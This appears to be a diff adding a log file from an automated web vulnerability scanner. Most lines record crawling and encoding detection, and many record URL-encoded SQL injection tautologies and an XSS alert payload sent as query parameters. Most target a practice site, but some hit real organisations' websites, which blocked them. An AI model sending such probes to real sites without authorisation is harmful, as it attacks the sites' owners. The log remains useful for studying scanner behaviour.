@@ -1,0 +1,862 @@
+2025-02-09 10:52:14,866 - ERROR - An error occurred while crawling sharnbasvauniversity.edu.in: Invalid URL 'sharnbasvauniversity.edu.in': No scheme supplied. Perhaps you meant https://sharnbasvauniversity.edu.in?
+2025-02-09 10:53:20,937 - ERROR - HTTP error occurred while crawling https://pkuniversity.edu.in/: 406 Client Error: Not Acceptable for url: https://pkuniversity.edu.in/
+2025-02-09 10:53:40,438 - INFO - Detected encoding: utf-8
+2025-02-09 10:53:41,908 - INFO - Detected encoding: utf-8
+2025-02-09 10:53:43,484 - INFO - Detected encoding: utf-8
+2025-02-09 10:53:45,714 - INFO - Detected encoding: utf-8
+2025-02-09 10:53:46,697 - ERROR - Error testing SQL injection on https://www.pha.org.pk/sro_list.php?catid=1: 403 Client Error: Access Denied for url: https://www.pha.org.pk/sro_list.php?catid=1&id=%27+OR+%271%27%3D%271%27+%2F%2A
+2025-02-09 10:53:48,398 - INFO - Detected encoding: utf-8
+2025-02-09 10:53:49,975 - INFO - Detected encoding: utf-8
+2025-02-09 10:53:51,900 - INFO - Detected encoding: utf-8
+2025-02-09 10:53:53,639 - INFO - Detected encoding: utf-8
+2025-02-09 10:53:58,271 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:00,035 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:01,762 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:02,732 - ERROR - Error testing XSS on https://www.pha.org.pk/sro_list.php?catid=1: 403 Client Error: Access Denied for url: https://www.pha.org.pk/sro_list.php?catid=1&q=%3Cscript%3Ealert%28%27XSS%27%29%3C%2Fscript%3E
+2025-02-09 10:54:06,891 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:08,340 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:09,898 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:11,556 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:16,688 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:18,170 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:19,666 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:21,166 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:22,649 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:24,362 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:26,095 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:27,510 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:29,077 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:34,761 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:36,277 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:37,981 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:39,577 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:44,429 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:46,057 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:47,507 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:50,580 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:52,243 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:53,825 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:55,313 - INFO - Detected encoding: utf-8
+2025-02-09 10:54:57,119 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:00,571 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:02,129 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:03,657 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:05,319 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:06,993 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:08,563 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:10,388 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:12,020 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:14,146 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:15,969 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:20,730 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:22,416 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:24,179 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:34,386 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:37,897 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:39,438 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:41,031 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:42,743 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:45,839 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:47,268 - INFO - Detected encoding: utf-8
+2025-02-09 10:55:47,338 - INFO - Report saved to Reports\PK university .pdf
+2025-02-09 11:14:00,488 - INFO - Detected encoding: utf-8
+2025-02-09 11:14:07,793 - INFO - Detected encoding: utf-8
+2025-02-09 11:14:12,438 - INFO - Detected encoding: utf-8
+2025-02-09 11:14:14,013 - INFO - Detected encoding: utf-8
+2025-02-09 11:14:15,144 - ERROR - Error testing SQL injection on https://www.pha.org.pk/sro_list.php?catid=1: 403 Client Error: Access Denied for url: https://www.pha.org.pk/sro_list.php?catid=1&id=%27+OR+%271%27%3D%271%27+%2F%2A
+2025-02-09 11:14:16,603 - INFO - Detected encoding: utf-8
+2025-02-09 11:14:18,027 - INFO - Detected encoding: utf-8
+2025-02-09 11:14:27,170 - INFO - Detected encoding: utf-8
+2025-02-09 11:14:31,679 - INFO - Detected encoding: utf-8
+2025-02-09 11:14:33,380 - INFO - Detected encoding: utf-8
+2025-02-09 11:14:34,900 - INFO - Detected encoding: utf-8
+2025-02-09 11:14:36,426 - INFO - Detected encoding: utf-8
+2025-02-09 11:14:36,446 - INFO - Report saved to Reports\PK university .pdf
+2025-02-09 11:22:59,642 - INFO - Detected encoding: utf-8
+2025-02-09 11:23:01,010 - INFO - Detected encoding: utf-8
+2025-02-09 11:23:02,428 - INFO - Detected encoding: utf-8
+2025-02-09 11:23:03,915 - INFO - Detected encoding: utf-8
+2025-02-09 11:23:07,876 - ERROR - Error testing SQL injection on https://www.pha.org.pk/hindustry.php: 403 Client Error: Access Denied for url: https://www.pha.org.pk/hindustry.php?id=%27+OR+%271%27%3D%271%27+%2F%2A
+2025-02-09 11:23:09,412 - INFO - Detected encoding: utf-8
+2025-02-09 11:23:11,083 - INFO - Detected encoding: utf-8
+2025-02-09 11:23:12,462 - INFO - Detected encoding: utf-8
+2025-02-09 11:23:13,804 - INFO - Detected encoding: utf-8
+2025-02-09 11:23:15,276 - INFO - Detected encoding: utf-8
+2025-02-09 11:23:16,593 - INFO - Detected encoding: utf-8
+2025-02-09 11:23:17,849 - INFO - Detected encoding: utf-8
+2025-02-09 11:23:17,864 - INFO - Report saved to Reports\Pki.pdf
+2025-02-09 11:25:29,435 - INFO - Detected encoding: ascii
+2025-02-09 11:25:29,989 - INFO - Detected encoding: ascii
+2025-02-09 11:25:30,554 - INFO - Detected encoding: utf-8
+2025-02-09 11:25:31,099 - INFO - Detected encoding: ascii
+2025-02-09 11:25:31,642 - INFO - Detected encoding: ascii
+2025-02-09 11:25:32,175 - INFO - Detected encoding: ascii
+2025-02-09 11:25:32,723 - INFO - Detected encoding: ascii
+2025-02-09 11:25:33,267 - INFO - Detected encoding: ascii
+2025-02-09 11:25:33,801 - INFO - Detected encoding: ascii
+2025-02-09 11:25:34,362 - INFO - Detected encoding: ascii
+2025-02-09 11:25:34,864 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/styles.css: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/styles.css
+2025-02-09 11:25:35,401 - INFO - Detected encoding: ascii
+2025-02-09 11:25:35,951 - INFO - Detected encoding: ascii
+2025-02-09 11:25:36,509 - INFO - Detected encoding: ascii
+2025-02-09 11:25:37,310 - INFO - Detected encoding: ascii
+2025-02-09 11:25:37,862 - INFO - Detected encoding: ascii
+2025-02-09 11:25:38,413 - INFO - Detected encoding: ascii
+2025-02-09 11:25:38,967 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/privacy.php: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/privacy.php
+2025-02-09 11:25:39,512 - INFO - Detected encoding: ascii
+2025-02-09 11:25:40,043 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/images/1.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/1.jpg
+2025-02-09 11:25:40,569 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/
+2025-02-09 11:25:41,107 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg
+2025-02-09 11:25:41,626 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/Details/web-camera-a4tech/2/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/web-camera-a4tech/2/
+2025-02-09 11:25:44,207 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/images/3.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/3.jpg
+2025-02-09 11:25:44,742 - ERROR - HTTP error occurred while crawling http://testphp.vulnweb.com/Details/color-printer/3/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/color-printer/3/
+2025-02-09 11:25:45,271 - INFO - Detected encoding: ascii
+2025-02-09 11:25:45,823 - INFO - Detected encoding: ascii
+2025-02-09 11:25:50,658 - INFO - Detected encoding: utf-8
+2025-02-09 11:25:51,202 - INFO - Detected encoding: ascii
+2025-02-09 11:25:51,771 - INFO - Detected encoding: ascii
+2025-02-09 11:25:52,296 - INFO - Detected encoding: ascii
+2025-02-09 11:25:52,898 - INFO - Detected encoding: utf-8
+2025-02-09 11:25:53,487 - INFO - Detected encoding: utf-8
+2025-02-09 11:25:54,030 - INFO - Detected encoding: ascii
+2025-02-09 11:25:54,596 - INFO - Detected encoding: utf-8
+2025-02-09 11:25:55,156 - INFO - Detected encoding: utf-8
+2025-02-09 11:25:55,693 - INFO - Detected encoding: ascii
+2025-02-09 11:25:56,281 - INFO - Detected encoding: utf-8
+2025-02-09 11:25:56,844 - INFO - Detected encoding: utf-8
+2025-02-09 11:25:57,412 - INFO - Detected encoding: ascii
+2025-02-09 11:25:58,260 - INFO - Detected encoding: utf-8
+2025-02-09 11:25:59,124 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:04,073 - INFO - Detected encoding: ascii
+2025-02-09 11:26:04,940 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:05,805 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:06,355 - INFO - Detected encoding: ascii
+2025-02-09 11:26:06,900 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:07,498 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:08,034 - INFO - Detected encoding: ascii
+2025-02-09 11:26:10,297 - INFO - Detected encoding: ascii
+2025-02-09 11:26:10,848 - INFO - Detected encoding: ascii
+2025-02-09 11:26:11,728 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:12,599 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:13,153 - INFO - Detected encoding: ascii
+2025-02-09 11:26:13,700 - INFO - Detected encoding: ascii
+2025-02-09 11:26:14,245 - INFO - Detected encoding: ascii
+2025-02-09 11:26:14,801 - INFO - Detected encoding: ascii
+2025-02-09 11:26:15,328 - INFO - Detected encoding: ascii
+2025-02-09 11:26:15,876 - INFO - Detected encoding: ascii
+2025-02-09 11:26:16,427 - INFO - Detected encoding: ascii
+2025-02-09 11:26:16,992 - INFO - Detected encoding: ascii
+2025-02-09 11:26:17,527 - INFO - Detected encoding: ascii
+2025-02-09 11:26:19,082 - INFO - Detected encoding: ascii
+2025-02-09 11:26:19,616 - INFO - Detected encoding: ascii
+2025-02-09 11:26:20,169 - INFO - Detected encoding: ascii
+2025-02-09 11:26:20,719 - INFO - Detected encoding: ascii
+2025-02-09 11:26:21,254 - INFO - Detected encoding: ascii
+2025-02-09 11:26:21,806 - INFO - Detected encoding: ascii
+2025-02-09 11:26:22,366 - INFO - Detected encoding: ascii
+2025-02-09 11:26:22,940 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:23,538 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:24,131 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:24,715 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:25,282 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:25,882 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:26,466 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:27,064 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:28,633 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:29,217 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:29,771 - INFO - Detected encoding: ascii
+2025-02-09 11:26:30,323 - INFO - Detected encoding: ascii
+2025-02-09 11:26:30,866 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/web-camera-a4tech/2/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/web-camera-a4tech/2/?id=%27+OR+%271%27%3D%271
+2025-02-09 11:26:31,405 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/web-camera-a4tech/2/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/web-camera-a4tech/2/?id=%27+OR+%271%27%3D%271%27+--
+2025-02-09 11:26:31,948 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/web-camera-a4tech/2/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/web-camera-a4tech/2/?id=%27+OR+%271%27%3D%271%27+%2F%2A
+2025-02-09 11:26:32,493 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/web-camera-a4tech/2/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/web-camera-a4tech/2/?id=%27+OR+1%3D1%23
+2025-02-09 11:26:33,028 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/web-camera-a4tech/2/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/web-camera-a4tech/2/?id=%27+OR+%271%27%3D%271%27%23
+2025-02-09 11:26:33,577 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/web-camera-a4tech/2/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/web-camera-a4tech/2/?id=%27+OR+%271%27%3D%271%27+--+-
+2025-02-09 11:26:34,107 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/web-camera-a4tech/2/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/web-camera-a4tech/2/?id=%27+OR+%271%27%3D%271%27+AND+%271%27%3D%271
+2025-02-09 11:26:34,643 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/web-camera-a4tech/2/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/web-camera-a4tech/2/?id=%27+OR+%271%27%3D%271%27+OR+%271%27%3D%271%27
+2025-02-09 11:26:35,189 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/web-camera-a4tech/2/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/web-camera-a4tech/2/?id=%27+OR+%271%27%3D%271%27+OR+1%3D1%23
+2025-02-09 11:26:35,727 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/web-camera-a4tech/2/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/web-camera-a4tech/2/?id=%27+OR+1%3D1+--
+2025-02-09 11:26:36,251 - INFO - Detected encoding: ascii
+2025-02-09 11:26:38,146 - INFO - Detected encoding: ascii
+2025-02-09 11:26:38,714 - INFO - Detected encoding: ascii
+2025-02-09 11:26:39,263 - INFO - Detected encoding: ascii
+2025-02-09 11:26:39,809 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/?id=%27+OR+%271%27%3D%271
+2025-02-09 11:26:40,340 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/?id=%27+OR+%271%27%3D%271%27+--
+2025-02-09 11:26:40,872 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/?id=%27+OR+%271%27%3D%271%27+%2F%2A
+2025-02-09 11:26:41,420 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/?id=%27+OR+1%3D1%23
+2025-02-09 11:26:41,971 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/?id=%27+OR+%271%27%3D%271%27%23
+2025-02-09 11:26:42,483 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/?id=%27+OR+%271%27%3D%271%27+--+-
+2025-02-09 11:26:43,027 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/?id=%27+OR+%271%27%3D%271%27+AND+%271%27%3D%271
+2025-02-09 11:26:43,575 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/?id=%27+OR+%271%27%3D%271%27+OR+%271%27%3D%271%27
+2025-02-09 11:26:44,119 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/?id=%27+OR+%271%27%3D%271%27+OR+1%3D1%23
+2025-02-09 11:26:44,665 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/network-attached-storage-dlink/1/?id=%27+OR+1%3D1+--
+2025-02-09 11:26:45,207 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/color-printer/3/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/color-printer/3/?id=%27+OR+%271%27%3D%271
+2025-02-09 11:26:45,735 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/color-printer/3/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/color-printer/3/?id=%27+OR+%271%27%3D%271%27+--
+2025-02-09 11:26:46,265 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/color-printer/3/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/color-printer/3/?id=%27+OR+%271%27%3D%271%27+%2F%2A
+2025-02-09 11:26:46,804 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/color-printer/3/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/color-printer/3/?id=%27+OR+1%3D1%23
+2025-02-09 11:26:48,098 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/color-printer/3/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/color-printer/3/?id=%27+OR+%271%27%3D%271%27%23
+2025-02-09 11:26:48,618 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/color-printer/3/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/color-printer/3/?id=%27+OR+%271%27%3D%271%27+--+-
+2025-02-09 11:26:49,148 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/color-printer/3/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/color-printer/3/?id=%27+OR+%271%27%3D%271%27+AND+%271%27%3D%271
+2025-02-09 11:26:49,694 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/color-printer/3/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/color-printer/3/?id=%27+OR+%271%27%3D%271%27+OR+%271%27%3D%271%27
+2025-02-09 11:26:51,237 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/color-printer/3/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/color-printer/3/?id=%27+OR+%271%27%3D%271%27+OR+1%3D1%23
+2025-02-09 11:26:52,786 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/Details/color-printer/3/: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/Details/color-printer/3/?id=%27+OR+1%3D1+--
+2025-02-09 11:26:57,286 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:57,902 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:58,500 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:59,099 - INFO - Detected encoding: utf-8
+2025-02-09 11:26:59,684 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:00,268 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:00,851 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:01,462 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:02,049 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:02,633 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:03,216 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:03,800 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:11,676 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:12,256 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:12,841 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:15,686 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:16,253 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:16,853 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:17,420 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:17,987 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:18,546 - INFO - Detected encoding: ascii
+2025-02-09 11:27:19,090 - INFO - Detected encoding: ascii
+2025-02-09 11:27:19,633 - INFO - Detected encoding: ascii
+2025-02-09 11:27:20,184 - INFO - Detected encoding: ascii
+2025-02-09 11:27:20,737 - INFO - Detected encoding: ascii
+2025-02-09 11:27:21,262 - INFO - Detected encoding: ascii
+2025-02-09 11:27:21,801 - INFO - Detected encoding: ascii
+2025-02-09 11:27:22,297 - INFO - Detected encoding: ascii
+2025-02-09 11:27:24,894 - INFO - Detected encoding: ascii
+2025-02-09 11:27:25,432 - INFO - Detected encoding: ascii
+2025-02-09 11:27:25,947 - INFO - Detected encoding: ascii
+2025-02-09 11:27:26,502 - INFO - Detected encoding: ascii
+2025-02-09 11:27:27,047 - INFO - Detected encoding: ascii
+2025-02-09 11:27:27,604 - INFO - Detected encoding: ascii
+2025-02-09 11:27:28,459 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:29,321 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:29,920 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:30,513 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:31,380 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:32,973 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:33,837 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:34,436 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:35,021 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:35,901 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:36,446 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271
+2025-02-09 11:27:36,994 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271%27+--
+2025-02-09 11:27:37,514 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271%27+%2F%2A
+2025-02-09 11:27:38,056 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+1%3D1%23
+2025-02-09 11:27:38,605 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271%27%23
+2025-02-09 11:27:39,145 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271%27+--+-
+2025-02-09 11:27:39,650 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271%27+AND+%271%27%3D%271
+2025-02-09 11:27:40,192 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271%27+OR+%271%27%3D%271%27
+2025-02-09 11:27:40,728 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+%271%27%3D%271%27+OR+1%3D1%23
+2025-02-09 11:27:42,017 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/2.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/2.jpg?id=%27+OR+1%3D1+--
+2025-02-09 11:27:43,597 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:45,475 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:46,344 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:47,238 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:48,824 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:49,408 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:50,286 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:51,163 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:52,005 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:52,882 - INFO - Detected encoding: utf-8
+2025-02-09 11:27:53,413 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/1.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/1.jpg?id=%27+OR+%271%27%3D%271
+2025-02-09 11:27:53,940 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/1.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/1.jpg?id=%27+OR+%271%27%3D%271%27+--
+2025-02-09 11:27:54,470 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/1.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/1.jpg?id=%27+OR+%271%27%3D%271%27+%2F%2A
+2025-02-09 11:27:55,003 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/1.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/1.jpg?id=%27+OR+1%3D1%23
+2025-02-09 11:27:55,538 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/1.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/1.jpg?id=%27+OR+%271%27%3D%271%27%23
+2025-02-09 11:27:56,085 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/1.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/1.jpg?id=%27+OR+%271%27%3D%271%27+--+-
+2025-02-09 11:27:56,632 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/1.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/1.jpg?id=%27+OR+%271%27%3D%271%27+AND+%271%27%3D%271
+2025-02-09 11:27:57,179 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/1.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/1.jpg?id=%27+OR+%271%27%3D%271%27+OR+%271%27%3D%271%27
+2025-02-09 11:27:57,725 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/1.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/1.jpg?id=%27+OR+%271%27%3D%271%27+OR+1%3D1%23
+2025-02-09 11:27:58,248 - ERROR - Error testing SQL injection on http://testphp.vulnweb.com/images/1.jpg: 404 Client Error: Not Found for url: http://testphp.vulnweb.com/images/1.jpg?id=%27+OR+1%3D1+--
+2025-02-09 11:27:58,816 - INFO - Detected encoding: ascii
+2025-02-09 11:28:03,781 - INFO - Detected encoding: utf-8
+2025-02-09 11:28:04,642 - INFO - Detected encoding: utf-8
+2025-02-09 11:28:05,504 - INFO - Detected encoding: utf-8
+2025-02-09 11:28:06,409 - INFO - Detected encoding: utf-8
+2025-02-09 11:28:07,303 - INFO - Detected encoding: utf-8
+2025-02-09 11:28:08,191 - INFO - Detected encoding: utf-8
+2025-02-09 11:28:11,020 - INFO - Detected encoding: utf-8
+2025-02-09 11:28:11,920 - INFO - Detected encoding: utf-8
+2025-02-09 11:28:12,802 - INFO - Detected encoding: utf-8
+2025-02-09 11:28:13,681 - INFO - Detected encoding: utf-8
